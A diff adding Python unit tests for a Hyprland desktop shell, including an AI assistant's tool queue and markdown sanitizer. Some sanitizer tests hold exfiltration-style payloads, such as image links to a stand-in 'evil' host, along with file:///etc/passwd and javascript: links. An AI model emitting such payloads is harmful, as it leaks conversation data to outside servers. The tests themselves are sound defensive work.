@@ -359,6 +359,114 @@ class DisplayMenu(unittest.TestCase):
         self.assertNotIn("60 Hz (Smooth)", self.menu([dock])[0])
 
 
+class DisplayArrangement(unittest.TestCase):
+    """overlay/tools/display-manager.py against a hyprctl that keeps what it is told."""
+    def setUp(self):
+        spec = importlib.util.spec_from_file_location("display_manager", REPO / "overlay/tools/display-manager.py")
+        self.dm = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(self.dm)
+        folder = tempfile.TemporaryDirectory()
+        self.addCleanup(folder.cleanup)
+        self.dm.ROOT = Path(folder.name)
+        self.dm.subprocess = mock.Mock()  # the watchdog
+        self.dm.ctl = self.ctl
+        self.dm.lid_closed = lambda: self.lid
+        self.lid, self.applied, self.live = False, 0, {}
+        self.plug("eDP-1", 0)
+        self.plug("DP-1", 1600, 2560, 1440)
+
+    def plug(self, name, x, width=1920, height=1080, **more):
+        self.live[name] = {"name": name, "width": width, "height": height, "refreshRate": 60.0, "x": x, "y": 0, "scale": 1, "transform": 0, "disabled": False, **more}
+
+    def ctl(self, *words):
+        if words[0] == "monitors":
+            return json.dumps(list(self.live.values()))
+        self.applied += 1
+        for line in words[1].splitlines():
+            m = self.live[re.search(r'output="([^"]+)"', line)[1]]
+            m["disabled"] = "disabled=true" in line
+            for key, value in re.findall(r'(mode|position|scale|mirror)="?([^",})]*)', line):
+                if key == "position" and value == "auto":
+                    m["x"] = max((o["x"] + o["width"] for o in self.live.values() if o is not m and not o["disabled"]), default=0)
+                elif key == "position":
+                    m["x"], m["y"] = map(int, value.split("x"))
+                if key == "scale":
+                    m["scale"] = float(value)
+                if key == "mirror":
+                    m["mirrorOf"] = value or "none"
+        return "ok"
+
+    def save(self, **change):
+        specs = [self.dm.spec(m) for m in self.live.values()]
+        for s in specs:
+            s.update(change.get(s["output"].replace("-", ""), {}))
+        token = self.dm.command({"action": "preview", "specs": specs})["pending"]["token"]
+        self.dm.command({"action": "confirm", "token": token})
+        return {s["output"]: s for s in json.loads((self.dm.ROOT / "saved.json").read_text())["specs"]}
+
+    def restore(self):
+        self.applied = 0
+        self.dm.command({"action": "restore"})
+        return self.applied
+
+    def test_the_panel_under_a_closed_lid_is_not_saved_as_off(self):
+        self.lid = self.live["eDP-1"]["disabled"] = True
+        self.live["DP-1"]["x"] = 1920
+        saved = self.save(DP1={"scale": 2})["eDP-1"]
+        self.assertEqual((saved["disabled"], saved["mode"], saved["position"]), (False, "preferred", "auto"))
+        self.assertEqual(self.restore(), 0)
+        self.lid = self.live["eDP-1"]["disabled"] = False
+        self.assertEqual(self.restore(), 0)
+        del self.live["DP-1"]
+        self.assertEqual((self.restore(), self.live["eDP-1"]["disabled"]), (0, False))
+
+    def test_an_earlier_arrangement_of_the_panel_is_kept(self):
+        self.save(eDP1={"scale": 1.5})
+        self.lid = self.live["eDP-1"]["disabled"] = True
+        saved = self.save(DP1={"position": "0x0"})
+        self.assertEqual((saved["eDP-1"]["scale"], saved["eDP-1"]["disabled"], saved["eDP-1"]["position"]), (1.5, False, "auto"))
+        self.assertEqual((self.restore(), self.live["eDP-1"]["disabled"]), (0, True), "the lid is still closed")
+        self.lid = False
+        self.assertEqual((self.restore(), self.live["eDP-1"]["disabled"], self.live["eDP-1"]["scale"]), (1, False, 1.5))
+        self.assertEqual(self.restore(), 0, "a place that Hyprland chose is no difference")
+
+    def test_a_panel_switched_off_by_choice_stays_off(self):
+        self.assertTrue(self.save(eDP1={"disabled": True})["eDP-1"]["disabled"])
+        self.live["eDP-1"]["disabled"] = False
+        self.assertEqual((self.restore(), self.live["eDP-1"]["disabled"]), (1, True))
+
+    def test_other_displays_are_another_arrangement(self):
+        self.save(DP1={"position": "0x0"}, eDP1={"position": "2560x0"})
+        self.live["DP-1"]["x"] = 1600
+        self.assertEqual((self.restore(), self.live["DP-1"]["x"]), (1, 0))
+        self.plug("HDMI-A-1", 5000)
+        self.live["DP-1"]["x"] = 1600
+        self.assertEqual(self.restore(), 0)
+
+    def test_a_mirror_of_the_closed_panel(self):
+        self.save(DP1={"mirror": "eDP-1"})
+        self.lid = True
+        self.assertEqual((self.restore(), self.live["DP-1"]["mirrorOf"], self.live["eDP-1"]["disabled"]), (1, "none", False),
+                         "the panel is left to macos-displays.lua, which switches it on again too")
+
+    def test_no_two_displays_at_one_place_when_the_lid_opens(self):
+        self.lid = self.live["eDP-1"]["disabled"] = True
+        self.live["DP-1"]["x"] = 0
+        self.save(DP1={"scale": 2})
+        self.lid = self.live["eDP-1"]["disabled"] = False  # with the rule of hyprland.lua: 0x0
+        self.assertEqual((self.restore(), self.live["eDP-1"]["x"], self.live["DP-1"]["x"]), (1, 2560, 0))
+        self.assertEqual(self.restore(), 0)
+
+    def test_only_the_panel_and_the_lid_closed(self):
+        self.save(DP1={"disabled": True})
+        self.live["DP-1"]["disabled"], self.lid = False, True
+        self.assertEqual((self.restore(), self.live["DP-1"]["disabled"]), (0, False))
+
+    def test_a_display_that_arrives_gets_its_arrangement(self):
+        text = (REPO / "overlay/services/MonitorState.qml").read_text(encoding="utf-8")
+        self.assertRegex(text, r"if\(arrived\)root\.send\(\{action:'restore'\}\)")
+
+
 class WifiPassword(unittest.TestCase):
     """The password field empties itself when the prompt is hidden, which happens at once."""
 
@@ -534,21 +642,23 @@ class Assistant(unittest.TestCase):
     PRELUDE = """
 const I18n = {tr: s => s};
 const sent = [], shown = {rows: [], append(e) { this.rows.push(e); }, clear() { this.rows = []; }, setProperty() {}, get count() { return this.rows.length; }};
-const session = {messages: [], entries: [], chatId: "x", systemPrompt: ""};
+const session = {messages: [], entries: [], chatId: "x", systemPrompt: "", refresh() {}};
+const _drawing = {running: false, start() {}, stop() {}};
+const AiText = (() => {%s
+return {entries, fenced, clip}; })();
 const AiCommands = {isSlashCommand: () => false}, AiConfig = {}, saved = [];
 const AiChats = {saveChat(m) { saved.push(JSON.stringify(m)); return "x"; }, loadChat(id, done) { done({messages: [{role: "user", content: "old"}]}); }};
-const AiToolSchema = {toAction: (name, args) => name === "run" ? {type: "run", cmd: args.cmd} : null};
+const AiToolSchema = {toAction: (name, args) => name === "run" ? {type: "run", cmd: args.command} : null};
 const provider = {abort() {}, requestTitle() {}, send(m) { sent.push(JSON.parse(JSON.stringify(m))); },
     toolResults: (format, results) => [{role: "user", nativeToolResults: results.map(r => ({id: r.id, content: r.output}))}]};
-const toolQueue = (() => { const proc = {pendingErr: ""}; const root = {queue: [], busy: false, _editPath: "", _editList: [], _abandoned: false, get current() { return this.queue[0] || null; }};
+const toolQueue = (() => { const proc = {signals: [], signal(n) { this.signals.push(n); }}; const root = {queue: [], busy: false, _editPath: "", _editList: [], _abandoned: false, _stopped: false, longest: 600, runner: "RUN", get current() { return this.queue[0] || null; }};
 %s
-const _handleDone = %s;
-return Object.assign(root, {proc, done: _handleDone, _emit, _blocked, isDangerous, _enqueueOrBlock, _describeForBlock, _dangerousPath, _toBase64}, {parseActions, enqueueFromToolCall, clearQueue, rejectCurrent, approveCurrent}); })();
+return Object.assign(root, {proc, done: (out, err, status) => _finish(out, err || "", status || 0), _emit, _blocked, isDangerous, _enqueueOrBlock, _describeForBlock, _dangerousPath}, {parseActions, enqueueFromToolCall, clearQueue, rejectCurrent, approveCurrent}); })();
 const root = {loading: false, _reply: "", _replyIndex: -1, _calls: [], _results: [], _refusal: "", _callFormat: "", replyGrew() {}};
 %s
-Object.assign(root, {_settle, _save, _stop});
+Object.assign(root, {_settle, _save, _stop, _flush, _keepReply});
 toolQueue.resultCallback = o => _giveResult(o); toolQueue.blockedCallback = (c, why) => _refuse(c, why);
-const call = (id, cmd, name) => ({id, name: name || "run", args: {cmd}});
+const call = (id, cmd, name) => ({id, name: name || "run", args: {command: cmd}});
 // What the services check: each call has one result, in the message after it.
 function broken(messages) {
     const bad = [];
@@ -564,14 +674,14 @@ const reply = (...calls) => { root._reply = "ok"; _endReply("anthropic", calls);
 
     def functions(self, name):
         text = (self.FOLDER / name).read_text(encoding="utf-8")
-        return "\n".join(re.findall(r"^    function [^\n]*}$|^    function .*?^    }", text, re.S | re.M)), text
+        return "\n".join(re.findall(r"^    function [^\n]*}$|^    function .*?^    }", text, re.S | re.M))
 
     def run_js(self, script):
-        tools, text = self.functions("AiTools.qml")
-        handler = re.search(r"^        function _handleDone(.*?^        })", text, re.S | re.M).group(1)
-        talk, _ = self.functions("AiConversation.qml")
+        tools = self.functions("AiTools.qml")
+        talk = self.functions("AiConversation.qml")
+        texts = (self.FOLDER / "AiText.js").read_text(encoding="utf-8").replace(".pragma library", "")
         with tempfile.TemporaryDirectory() as folder:
-            (Path(folder) / "ai.js").write_text(self.PRELUDE % (tools, "function" + handler, talk) + script, encoding="utf-8")
+            (Path(folder) / "ai.js").write_text(self.PRELUDE % (texts, tools, talk) + script, encoding="utf-8")
             return js("ai.js", "answer", folder=Path(folder))
 
     def test_two_calls_are_answered_together(self):
@@ -623,9 +733,9 @@ const answer = toolQueue.queue.length;"""), 1)
                 begin = f"toolQueue.queue = [{item}]; toolQueue.approveCurrent(); const read = toolQueue.proc.command;"
                 read = self.run_js(begin + "const answer = read;")
                 out = subprocess.run(read, capture_output=True).stdout.decode("utf-8", "replace")
-                write = self.run_js(begin + f"toolQueue.done({json.dumps(out)}); const answer = toolQueue.proc.command === read ? null : toolQueue.proc.command;")
+                write = self.run_js(begin + f"toolQueue.done({json.dumps(out)}); const answer = toolQueue.proc.command === read ? null : [toolQueue.proc.command, toolQueue.proc.payload];")
                 if write:
-                    subprocess.run(write, check=True, capture_output=True)
+                    subprocess.run(write[0], input=write[1].encode(), check=True, capture_output=True)
                 return bool(write)
             path.write_text("\n\n  No such file: \u00f1\nend\n\n", encoding="utf-8")
             self.assertTrue(edit("end", "fin"))
@@ -636,6 +746,83 @@ const answer = toolQueue.queue.length;"""), 1)
             path.unlink()
             self.assertFalse(edit("end", "fin"))
             self.assertFalse(path.exists())
+
+    def test_an_early_end_keeps_what_was_said(self):
+        messages, entries = self.run_js("""
+send("hi"); root._reply = "Half an ans"; fail("x: the connection was lost"); send("go on");
+const answer = [sent[1].map(m => m.role), session.entries.map(e => e.role)];""")
+        self.assertEqual(messages, ["user", "assistant", "user"])
+        self.assertEqual(entries, ["user", "assistant", "tool", "user"])
+
+    def test_stopping_a_command_that_runs(self):
+        results, signals, blocked = self.run_js("""
+send("hi"); reply(call("a", "sleep 99"), call("b", "ls")); toolQueue.approveCurrent(); toolQueue.rejectCurrent();
+toolQueue.done("so far", "", 143); toolQueue.approveCurrent(); toolQueue.done("two", "oh", 2);
+toolQueue.queue = [{type: "write", path: "/x", newContent: "y"}]; toolQueue.approveCurrent(); toolQueue.rejectCurrent();
+const answer = [sent[1][2].nativeToolResults, toolQueue.proc.signals, toolQueue._stopped];""")
+        self.assertEqual(results[0], {"id": "a", "content": "so far\n(stopped by the user)"})
+        self.assertEqual(results[1], {"id": "b", "content": "two\nstderr: oh\n(exit status 2)"})
+        self.assertEqual((signals, blocked), ([15], False), "a file on its way is written to the end")
+
+    def texts(self, expression):
+        return js("AiText.js", expression, folder=self.FOLDER)
+
+    MIXED = json.dumps([
+        {"role": "user", "content": "old " + "x" * 300}, {"role": "assistant", "content": "a"},
+        {"role": "user", "content": "q"}, {"role": "assistant", "content": ""},
+        {"role": "assistant", "content": "I look", "nativeProvider": "anthropic", "nativeToolCalls": [{"id": "1", "name": "run", "args": {"command": "ls"}}]},
+        {"role": "user", "nativeToolResults": [{"type": "tool_result", "tool_use_id": "1", "content": "file"}]},
+        {"role": "tool", "nativeToolCallId": "2", "content": "other"},
+        {"role": "user", "nativeFunctionResponses": [{"functionResponse": {"name": "run", "response": {"result": "third"}}}]}])
+
+    def test_what_a_service_is_sent(self):
+        """No empty message, no calls of another service, and the newest question whatever the length."""
+        same = self.texts(f"prepare({self.MIXED}, 'anthropic', true)")
+        self.assertEqual([("nativeToolCalls" in m or "nativeToolResults" in m) for m in same], [False, False, False, True, True, False, False])
+        other = self.texts(f"prepare({self.MIXED}, 'openai', false)")
+        self.assertEqual([m["content"] for m in other[3:]], ["I look\n[run: ls]", "[Tool output]\nfile", "[Tool output]\nother", "[Tool output]\nthird"])
+        self.assertTrue(all(set(m) == {"role", "content"} for m in other))
+        short = self.texts(f"prepare({self.MIXED}, 'anthropic', true, 200)")
+        self.assertEqual(short[0], {"role": "user", "content": "q"})
+        self.assertEqual(self.texts("prepare([{role: 'user', content: 'y'.repeat(999)}], 'openai', true, 10).length"), 1)
+
+    def test_a_saved_conversation_is_shown(self):
+        rows = self.texts(f"entries({self.MIXED})")
+        self.assertEqual([row["role"] for row in rows], ["user", "assistant", "user", "assistant", "tool", "tool", "tool"])
+        self.assertTrue(all(isinstance(row["content"], str) and row["content"] for row in rows))
+
+    def test_an_answer_loads_nothing(self):
+        """HTML and pictures in an answer would tell a server what was said."""
+        for text in ("![x](http://evil/?q=1)", "a <img src='http://evil/1'>", "\\` <img src=x> `", "`\n\n<IMG SRC=x>\n\n`",
+                     "    ```\n<img src=x>", "```\n```\n<img src=x>\n```", "~~~\n```\n~~~\n<table background='http://evil/2'>",
+                     "```sh\n<img src=x>\n![a](b)\n```", "<!-- x --><style>a{}</style>", "- x\n    ```\n```\n<img src=x>",
+                     "!![x](http://evil/?q=1)", "!!![x][r]\n\n[r]: http://evil/", "- ```\n  a\n  ```\n<div\nstyle=\"background-image:url(http://evil/)\">",
+                     "1. ~~~\n   a\n   ~~~\n<p title='>' style='x'>", "> ```\n<td\nbackground=x>"):
+            safe = self.texts(f"safeMarkdown({json.dumps(text)})")
+            self.assertNotRegex(safe, r"(?i)!\[|<(img|table|style|!)", text)
+            if re.match(r"[-1>]", text):
+                self.assertNotRegex(safe, r"<[a-zA-Z/]")
+        code = "```\nif (a < b && c<d) x = `y`;\nList<String> z;\n```\nand `Vec<u8>`, 1 < 2"
+        self.assertEqual(self.texts(f"safeMarkdown({json.dumps(code)})"), code)
+
+    def test_output(self):
+        self.assertEqual(self.texts("fenced('a ```` b').split('\\n')[0]"), "`````")
+        self.assertEqual(self.texts("clip('x'.repeat(50), 20).length < 70"), True)
+        self.assertEqual(self.texts("clip('short')"), "short")
+        self.assertEqual(self.texts("['https://a', 'file:///etc/passwd', 'javascript:x', 'mailto:a@b'].map(isLink)"), [True, False, False, True])
+
+    def test_an_action_is_shown_as_it_will_run(self):
+        """As rich text, a command could hide a part of itself from the person who approves it."""
+        window = (self.FOLDER / "AiWindow.qml").read_text(encoding="utf-8")
+        blocks = [block for _, block in re.findall(r"^( +)Text \{\n(.*?)^\1\}", window, re.M | re.S)
+                  if re.search(r"text: .*(pendingItem\.|modelData\.(old|new))", block)]
+        self.assertGreaterEqual(len(blocks), 4)
+        for block in blocks:
+            self.assertIn("textFormat: Text.PlainText", block)
+
+    def test_nothing_private_is_an_argument(self):
+        for name in ("AiConfig.qml", "AiChats.qml", "AiTools.qml"):
+            self.assertNotIn("base64", (self.FOLDER / name).read_text(encoding="utf-8"), name)
 
 
 class RecentItems(unittest.TestCase):
@@ -750,6 +937,89 @@ class Languages(unittest.TestCase):
         self.assertEqual([name for name, title in known if name != title], [])
 
 
+class Search(unittest.TestCase):
+    FOLDER = REPO / "overlay/ui/topbar/statusarea/spotlight"
+
+    def units(self, *texts):
+        number = "(t => ({ok: true, value: Number(t)}))"
+        return js("SpotlightUnits.js", f"{json.dumps(texts)}.map(t => (convert(t, {number}) || {{}}).text || null)", folder=self.FOLDER)
+
+    def test_bits_and_bytes(self):
+        """As in Tinycast: only a B on the other side says that the b was meant."""
+        self.assertEqual(self.units("100 Mb to MB", "1 GB to Mb", "800 Kb in KB", "1 Tb to GB", "5000 kb to MB"),
+                         ["12.5 MB", "8000 Mbit", "100 KB", "125 GB", "5 MB"])
+        self.assertEqual(self.units("1000 Mbit to Gb", "1 Gbit in Mb", "8 bits to b"), ["1 Gbit", "1000 Mbit", None])
+        self.assertEqual(self.units("5 gb to mb", "5 GB to MB", "5 Gb to mb", "1 gbit to mb"), ["5000 MB"] * 3 + ["125 MB"])
+
+    def query(self, expression):
+        """SpotlightQuery.js without the services that it imports."""
+        text = (self.FOLDER / "SpotlightQuery.js").read_text(encoding="utf-8")
+        text = "\n".join(line for line in text.split("\n") if not line.startswith((".import", ".pragma")))
+        fakes = ("const I18n = {tr: t => t, localeName: 'en'}; const Qt = {locale: () => ''}; const Rank = {has: (a, b) => a.toLowerCase().includes(b)};"
+                 "const Library = {formatNumber: String}; const Calc = {evaluate: t => ({ok: true, value: t})};"
+                 "const Services = {ShellConfig: {options: {spotlight: {aliases: {sh: 'Run ', calc: '='}}}}};\n")
+        with tempfile.TemporaryDirectory() as folder:
+            (Path(folder) / "q.js").write_text(fakes + re.sub(r"^const I18n\b.*$", "", text, flags=re.M), encoding="utf-8")
+            return js("q.js", expression, folder=Path(folder))
+
+    def test_what_is_a_sum(self):
+        yes = ["2+2", "3 × 4", "9 ÷ 3", "7 − 2", "2e3*2", "1.5E-3 + 1", "sqrt(2)", "2*pi", "1,5+2"]
+        self.assertEqual(self.query(f"{json.dumps(yes)}.map(isExpression)"), [True] * len(yes))
+        no = ["one", "2 e", "e2e tests", "3d print", "mp3"]
+        self.assertEqual(self.query(f"{json.dumps(no[2:] + no[:1])}.map(isExpression)"), [False] * 4)
+        self.assertEqual(js("SpotlightCalc.js", "['7 − 2', '3 × 4 ÷ 2', '2e3*2'].map(t => evaluate(t).value)", folder=self.FOLDER), [5, 6, 4000])
+
+    def test_an_alias_with_a_capital_letter(self):
+        self.assertEqual(self.query("['>Run ls', '>run ls', '>sh ls'].map(t => (commandRows(t, {actions: []})[0] || {}).value)"), ["ls"] * 3)
+
+    def test_deleted_files_are_not_found(self):
+        tool = load(REPO / "overlay/tools/spotlight_search.py", "spotlight_search")
+        with tempfile.TemporaryDirectory() as folder:
+            paths = [str(Path(folder) / f"note {n}.txt") for n in range(60)]
+            for path in paths[50:]:
+                Path(path).touch()
+            rows = [(path, path.lower(), path.rsplit("/", 1)[-1]) for path in paths]
+            self.assertEqual(tool.search(rows, "note"), paths[50:])
+
+    @unittest.skipUnless(sys.platform == "linux", "bash 5")
+    def test_a_command_ends(self):
+        script = js("BoundedRun.js", "script(1000, 100)", folder=REPO / "overlay/services")
+        def run(command):
+            began = time.monotonic()
+            # Files, not pipes: a pipe is read until the last program that holds it ends, and Quickshell does not do that.
+            with tempfile.TemporaryFile("w+") as out, tempfile.TemporaryFile("w+") as err:
+                code = subprocess.run(["timeout", "--kill-after=2", "2", "bash", "-c", script, "bash", command], stdout=out, stderr=err, timeout=20).returncode
+                took = time.monotonic() - began
+                out.seek(0)
+                err.seek(0)
+                return code, out.read(), err.read(), took
+        self.assertEqual(run("echo a; echo b >&2; exit 3")[:3], (3, "a\n", "b\n"))
+        code, out, _, took = run("yes")
+        self.assertEqual((len(out), took < 1.9), (1000, True))
+        self.assertNotEqual(code, 0)
+        code, out, _, took = run("echo so far; sleep 30")
+        self.assertEqual((code, out, took < 4), (124, "so far\n", True))
+        self.assertEqual(run("echo 'it'\\''s'; # note")[1], "it's\n")
+        code, out, err, took = run("sleep 8 & echo started; echo there >&2")  # like a server
+        self.assertEqual((code, out, err, took < 1.9), (0, "started\n", "there\n", True))
+
+    def test_the_same_command_twice(self):
+        """The first run ends when the second starts: its end is not the answer."""
+        text = (self.FOLDER / "ShellOutput.qml").read_text(encoding="utf-8")
+        self.assertIn("awaited = ++runs", text)
+        self.assertIn("startedFor !== root.awaited", text)
+
+    def test_a_sum_with_the_signs_of_a_calculator_leads(self):
+        text = (self.FOLDER / "SpotlightQuery.js").read_text(encoding="utf-8")
+        signs = re.search(r"if \((/\[.*?\]/)\.test\(needle\) &&", text)[1]
+        for needle in ("7*8", "7×8", "7÷8", "7−8"):
+            self.assertRegex(needle, signs[1:-1])
+
+    def test_names_of_files_in_addresses(self):
+        for name in ("SpotlightResults.qml", "SpotlightCategoryGrid.qml"):
+            self.assertNotRegex((self.FOLDER / name).read_text(encoding="utf-8"), r"[\"']file://[\"'] *\+", "a # or a % in the name ends the address")
+
+
 class DesktopKeys(unittest.TestCase):
     """The icon that an arrow key or a typed name selects."""
     # Columns count from the right edge.
@@ -770,6 +1040,188 @@ class DesktopKeys(unittest.TestCase):
         typed = {"n": "notes 2.txt", "notes.": "Notes.txt", "AR": "\u00c1rbol.txt", "b": "notes 2.txt", "zz": "Zoo"}
         calls = ",".join(f"named({names},{json.dumps(text)})" for text in typed)
         self.assertEqual(self.ask(f"[{calls},named([],'a')]"), list(typed.values()) + [None])
+
+
+class ClipboardHistory(unittest.TestCase):
+    def setUp(self):
+        folder = tempfile.TemporaryDirectory()
+        self.addCleanup(folder.cleanup)
+        self.home = Path(folder.name)
+        self.tool = load(REPO / "overlay/tools/clipboard-history.py", "clipboard_history")
+        self.store = self.tool.Store(self.home)
+        self.store.config.parent.mkdir(parents=True)
+        self.store.config.write_text(json.dumps({"spotlight": {"clipboard": {"maxEntries": 3, "retentionMinutes": 30}}}))
+
+    def copy(self, text, age=0):
+        # By its text and with a time of its own: the clock of files may stand still for some milliseconds.
+        self.store.execute("store", payload=(text.encode(), "text/plain", "app"))
+        path = next(p for p in self.store.folder.glob("*.txt") if p.read_text() == text)
+        self.copies = getattr(self, "copies", 0) + 1
+        then = time.time() - age * 60 - 5 + self.copies / 10
+        os.utime(path, (then, then))
+        return path
+
+    def shown(self):
+        return [row["preview"] for row in self.store.execute("list")]
+
+    def pin(self, path):
+        items = json.loads(self.store.meta.read_text())
+        items[str(path)]["pinned"] = True
+        self.store.meta.write_text(json.dumps(items))
+
+    def test_a_pinned_entry_stays(self):
+        kept = self.copy("kept", age=600)
+        self.pin(kept)
+        self.copy("gone", age=600)
+        for text in ("a", "b", "c", "d"):
+            self.copy(text)
+        self.assertEqual(sorted(self.shown()), ["b", "c", "d", "kept"])
+        self.store.execute("clear")
+        self.assertEqual((self.shown(), kept.exists()), ([], True))
+
+    def test_a_damaged_state_does_not_stop_it(self):
+        kept = self.copy("before")
+        self.store.meta.write_text('{"half')
+        self.copy("after")
+        self.assertEqual(sorted(self.shown()), ["after", "before"])
+        self.assertTrue(kept.exists())
+        self.assertEqual(self.store.meta.with_suffix(".broken").read_text(), '{"half')
+
+    def kind(self, *types):
+        def output(command, **_):
+            return "\n".join(types).encode() if "--list-types" in command else b"\x89PNG\r\n\x1a\n" if "image/png" in command else b"text"
+        with mock.patch.object(self.tool.subprocess, "check_output", output), mock.patch.object(self.tool, "active_window", dict), \
+                mock.patch.object(self.tool.sys, "stdin", mock.Mock(buffer=mock.Mock(read=lambda: b"x"))):
+            return self.tool.capture()[1]
+
+    def test_what_is_kept_of_a_selection(self):
+        self.assertEqual(self.kind("image/png", "text/plain", "text/rtf"), "text/plain", "cells of a sheet")
+        self.assertEqual(self.kind("application/x-openoffice-embed-source-xml;windows_formatetc", "image/png", "text/plain;charset=utf-8"), "text/plain;charset=utf-8")
+        self.assertEqual(self.kind("text/html", "image/png"), "image/png")
+        self.assertEqual(self.kind("image/png", "text/plain"), "image/png")
+        self.assertEqual(self.kind("image/png", "text/rtf"), "image/png")
+
+
+class QuickLook(unittest.TestCase):
+    def setUp(self):
+        folder = tempfile.TemporaryDirectory()
+        self.addCleanup(folder.cleanup)
+        self.folder = Path(folder.name)
+        self.backend = load(REPO / "overlay/quicklook/backend.py", "quicklook_backend")
+        self.backend.application_name = lambda mime: ""
+
+    def show(self, name, data):
+        (self.folder / name).write_bytes(data)
+        return self.backend.describe(str(self.folder / name))
+
+    def test_text_of_any_age(self):
+        self.assertEqual(self.show("a.txt", "Ñandú".encode("utf-16"))["text"], "Ñandú")
+        self.assertEqual(self.show("b.txt", "Ñandú €\r\n".encode("cp1252"))["text"], "Ñandú €\r\n")
+        self.assertEqual(self.show("c.txt", "\ufeffÑandú".encode())["text"], "Ñandú")
+        self.assertEqual(self.show("d", b"\x7fELF\x02\x01\x00\x00")["kind"], "binary")
+        self.assertEqual(self.show("e", bytes([1, 2, 200]))["kind"], "binary")
+        self.assertEqual(self.show("f.txt", b"")["kind"], "text")
+        long = self.show("long.txt", b"x" + "ñ".encode() * self.backend.MAX_TEXT)
+        self.assertEqual(long["kind"], "text")
+        self.assertIn("truncated", long["text"][-60:])
+
+    def test_typescript_is_no_film(self):
+        self.assertEqual(self.show("a.ts", b"export const a = 1\n")["kind"], "text")
+        for number, text in enumerate((b"/** Get the user */\n" * 20, b"GRAPH = 1\n", b"G", b"")):
+            self.assertEqual(self.show(f"c{number}.ts", text)["kind"], "text", text)
+        packet = b"\x47" + bytes(187)
+        self.assertEqual(self.show("b.ts", packet * 3)["kind"], "video")
+        self.assertEqual(self.show("b.m2ts", (bytes(4) + packet) * 3)["kind"], "video")
+        self.assertEqual(self.show("e.MTS", (bytes(4) + packet) * 3)["kind"], "video")
+        self.assertEqual(self.show("d.ts", (bytes(4) + packet) * 3)["kind"], "video")
+
+    def test_a_pipe_does_not_wait(self):
+        os.mkfifo(self.folder / "pipe.txt")
+        self.assertEqual(self.backend.describe(str(self.folder / "pipe.txt"))["kind"], "info")
+
+    def test_a_copy_beside_the_original(self):
+        source = self.folder / "clip.mp4"
+        source.write_bytes(b"x")
+        source.chmod(0o644)
+        def save():
+            return Path(self.backend.saved_copy(str(source), "trimmed", ".mp4", lambda target: target.write_bytes(b"new")))
+        first = save()
+        self.assertEqual((first.name, first.stat().st_mode & 0o777), ("clip trimmed.mp4", 0o644))
+        with mock.patch.object(self.backend.os, "link", side_effect=PermissionError(1, "FAT has no links")):
+            second = save()
+        self.assertEqual((second.name, second.read_bytes()), ("clip trimmed 2.mp4", b"new"))
+        with mock.patch.object(self.backend.os, "link", side_effect=OSError(28, "full")), self.assertRaises(OSError):
+            save()
+        self.assertEqual(sorted(p.name for p in self.folder.iterdir()), ["clip trimmed 2.mp4", "clip trimmed.mp4", "clip.mp4"])
+
+    def test_old_pictures_go(self):
+        for name, days in (("old.png", 40), ("new.png", 1), ("old.txt", 40)):
+            path = self.folder / name
+            path.touch()
+            os.utime(path, (time.time() - days * 86400,) * 2)
+        self.backend.prune(self.folder)
+        self.assertEqual(sorted(p.name for p in self.folder.iterdir()), ["new.png", "old.txt"])
+
+    def test_addresses_of_the_finder(self):
+        self.assertEqual(self.backend.resolved("file:///a%20b/%C3%B1(1)"), "file:///a%20b/%C3%B1%281%29", "one way to write a path")
+        files = {"trash:///a": (None, "file:///t/a"), "smb://nas/b": ("/run/gvfs/b c", None), "mtp://phone/c": (None, None)}
+        def new(uri):
+            path, target = files.get(uri, (uri.removeprefix("file://"), None))
+            return mock.Mock(get_path=lambda: path, query_info=lambda *_: mock.Mock(get_attribute_string=lambda _: target))
+        gio = mock.Mock()
+        gio.File.new_for_uri = new
+        with mock.patch.dict(sys.modules, {"gi": mock.Mock(), "gi.repository": mock.Mock(Gio=gio)}):
+            self.assertEqual([self.backend.resolved(uri) for uri in files], ["file:///t/a", "file:///run/gvfs/b%20c", "mtp://phone/c"])
+
+
+class Notifications(unittest.TestCase):
+    OVERLAY = REPO / "overlay"
+
+    def test_text_of_other_programs_is_not_markup(self):
+        """An <img> in it would be fetched from the internet, on the lock screen too."""
+        for name, shown in (("ui/lockscreen/LockNotifications.qml", ("card.title", "card.body")), ("rosa/overlays/IslandWindow.qml", ("comet.e.app", "comet.e.summary")),
+                            ("ui/topbar/statusarea/notifcenter/NotifStack.qml", ("root.appName",)), ("components/TahoeButton.qml", ("control.text",))):
+            text = (self.OVERLAY / name).read_text(encoding="utf-8")
+            for what in shown:
+                found = [m.start() for m in re.finditer(r"text: ?[^;\n]*" + re.escape(what), text)]
+                self.assertTrue(found, (name, what))
+                for at in found:
+                    self.assertRegex(text[max(0, at - 300):at + 300], r"textFormat: ?Text\.PlainText", (name, what))
+
+    def test_a_clicked_notification_is_closed(self):
+        text = (self.OVERLAY / "ui/topbar/statusarea/notifcenter/NotifService.qml").read_text(encoding="utf-8")
+        handler = text[text.index("function activateNotification"):text.index("id: historyEntry")]
+        for route in ("if (fileTarget)", "if (target.window)", 'if (urlTarget !== "")', "if (target.entry)"):
+            self.assertIn("root.dismissNotification(notification)", handler[handler.index(route):][:260], route)
+
+
+    def test_a_dismissed_banner_that_loses_its_place(self):
+        """A sixth banner removes the oldest, which may be on its way out: what was asked for is still done."""
+        text = (self.OVERLAY / "ui/topbar/statusarea/notifcenter/NotifPopup.qml").read_text(encoding="utf-8")
+        gone = text[text.index("Component.onDestruction:{"):][:400]
+        self.assertIn("if(dismissAfter)NotifService.dismissSoon(notifObj)", gone)
+        self.assertLess(text.index("wrap.dismissAfter=false;"), text.index("NotifService.finishPopup("), "once, not twice")
+
+
+class DockState(unittest.TestCase):
+    def test_saves_that_overlap_end(self):
+        """Quickshell starts a program that is told to run while it runs once more by itself."""
+        text = (REPO / "overlay/ui/dock/Dock.qml").read_text(encoding="utf-8")
+        save = re.search(r"^    function saveState\(\) {.*?^    }", text, re.S | re.M)[0]
+        with tempfile.TemporaryDirectory() as folder:
+            (Path(folder) / "d.js").write_text("""
+let starts = 0, queue = [];
+const dockRoot = {pinnedApps: [1], pinnedFiles: [], hiddenDestinations: [], _stateDir: "d", _statePath: "d/s"};
+const _stateSave = {_on: false, _next: false, again: false, command: [], get running() { return this._on; },
+    set running(v) { if (this._on) { this._next = v; return; } this._on = v; if (v) { starts++; this.used = this.command[2]; } },
+    exit() { this._on = false; if (this.again) { this.again = false; queue.push(saveState); } if (this._next) { this._next = false; this.running = true; } queue.splice(0).forEach(f => f()); }};
+%s
+saveState(); dockRoot.pinnedApps = [1, 2]; saveState(); dockRoot.pinnedApps = [1, 2, 3]; saveState();
+for (let i = 0; i < 50 && _stateSave.running; i++) _stateSave.exit();
+""" % save, encoding="utf-8")
